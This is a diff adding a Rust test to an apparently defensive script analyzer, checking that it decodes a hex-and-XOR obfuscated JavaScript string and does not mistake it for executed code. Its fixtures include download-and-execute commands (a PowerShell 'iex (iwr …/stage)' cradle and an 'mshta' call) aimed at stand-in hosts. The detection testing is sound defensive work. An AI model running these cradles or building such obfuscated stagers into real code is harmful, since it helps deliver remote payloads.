@@ -946,6 +946,55 @@ local raw = [[\065]]
 /// The hex/XOR fixture `unpack::js_xor_command` recovers: an `mshta` command
 /// line run through `child_process.exec`.
 const XOR_COMMAND: &str = "mshta https://program.fixturetests.net/control.hta";
+
+#[test]
+fn padded_repeating_xor_is_indexed_as_content_not_executed_code() {
+    let plain = "new ActiveXObject(\"WScript.Shell\").Run(\"powershell -Command iex (iwr https://example.invalid/stage)\");";
+    let key = b"q7Y";
+    let hex = hex::encode(
+        plain
+            .bytes()
+            .enumerate()
+            .map(|(i, b)| b ^ key[i % key.len()])
+            .collect::<Vec<_>>(),
+    );
+    let padded = hex
+        .chars()
+        .map(|c| c.to_string())
+        .collect::<Vec<_>>()
+        .join("☃♜");
+    let source = format!(
+        "var key = 'q7Y'; var data = '{padded}'; data = data.split('☃♜').join(''); var stage = ''; for (var i=0; i<data.length; i+=2) {{ var b=parseInt(data.substr(i,2),16); var k=key.charCodeAt((i/2)%key.length); stage+=String.fromCharCode(b^k); }} WScript.Echo(stage);"
+    );
+    let analyzer = UnifiedSourceAnalyzer::for_file_type(&FileType::JavaScript)
+        .unwrap()
+        .with_engine(crate::Engine::empty());
+    let report = analyzer.analyze_source(std::path::Path::new("input.js"), &source);
+    assert!(
+        report
+            .strings
+            .iter()
+            .any(|s| s.value.as_ref() == plain && s.encoding_chain == ["hex", "xor"])
+    );
+    assert!(
+        report.files.is_empty(),
+        "printing decoded text must not create an executed script layer"
+    );
+
+    for invalid in [
+        source.replace("b^k", "b^other"),
+        source.replace("data = data.split", "key = 'changed'; data = data.split"),
+        source.replace("var stage", "unknownSideEffect(); var stage"),
+        source.replace("var stage = ''", "var stage = 'prefix'"),
+        source.replace(".join('')", ".join(' ')"),
+        source.replace("var stage", "var String = 'shadowed'; var stage"),
+        source.replace("var b=parseInt", "varb=parseInt"),
+    ] {
+        let report = analyzer.analyze_source(std::path::Path::new("input.js"), &invalid);
+        assert!(!report.strings.iter().any(|s| s.value.as_ref() == plain));
+    }
+}
+
 fn xor_loop_source(key: u8) -> String {
     let blob = hex::encode(XOR_COMMAND.bytes().map(|b| b ^ key).collect::<Vec<_>>());
     format!(
